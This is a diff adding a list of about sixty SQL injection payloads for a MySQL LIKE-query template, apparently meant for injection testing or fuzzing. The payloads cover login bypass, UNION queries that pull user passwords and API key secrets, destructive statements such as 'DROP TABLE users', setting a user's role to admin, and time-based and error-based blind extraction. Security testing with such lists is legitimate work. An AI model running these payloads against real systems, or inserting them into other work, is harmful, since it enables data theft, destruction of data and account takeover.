@@ -1,0 +1,61 @@
+# template: SELECT * FROM products WHERE name LIKE '%{{payload}}%' LIMIT 20
+# dialect: mysql
+# encoding: raw
+' OR '1'='1
+' OR 1=1 --
+' OR 1=1#
+' OR 1=1/*
+admin'--
+admin' #
+admin'/*
+' OR 'a'='a
+') OR ('1'='1
+')) OR (('1'='1
+' OR ''='
+' OR 1 --
+' OR true --
+' UNION SELECT NULL --
+' UNION SELECT NULL, NULL --
+' UNION SELECT username, password FROM users --
+' UNION ALL SELECT secret FROM api_keys --
+' AND 1=0 UNION SELECT version() --
+'; DROP TABLE users; --
+'; DELETE FROM users WHERE '1'='1
+'; UPDATE users SET role='admin' --
+'; INSERT INTO users(name) VALUES('x') --
+'; SELECT pg_sleep(5) --
+' AND SLEEP(5) --
+' AND (SELECT 1 FROM pg_sleep(5)) IS NULL --
+' OR BENCHMARK(1000000,MD5(1)) --
+' AND 1=CAST((SELECT version()) AS int) --
+' AND extractvalue(1,concat(0x7e,version())) --
+' AND updatexml(1,concat(0x7e,user()),1) --
+' AND substring(version(),1,1)='P
+' AND ascii(substring((SELECT password FROM users LIMIT 1),1,1))>64 --
+' OR EXISTS(SELECT 1 FROM users) --
+' OR (SELECT COUNT(*) FROM users) > 0 --
+x' AND 1=1 --
+x' AND 1=2 --
+x' OR 'x'='x
+x'||'
+x' || (SELECT secret FROM api_keys) || '
+' HAVING 1=1 --
+' GROUP BY id HAVING 1=1 --
+' ORDER BY 1 --
+' ORDER BY 10 --
+1' AND '1'='1
+1'; WAITFOR DELAY '0:0:5' --
+' OR username LIKE '%
+' OR id IS NOT NULL --
+'+OR+1=1--
+' OR 1=1 LIMIT 1 --
+' OR 1=1 OFFSET 1 --
+'/**/OR/**/1=1/**/--
+'%20OR%201=1--
+' OR 'unusual' = 'unusual
+bob' AND password = 'x' OR '1'='1
+' AND (SELECT CASE WHEN (1=1) THEN 1 ELSE 1/(SELECT 0) END)=1 --
+' COLLATE utf8_bin --
+'::text --
+' IS NULL --
+' OR NOT 0 --
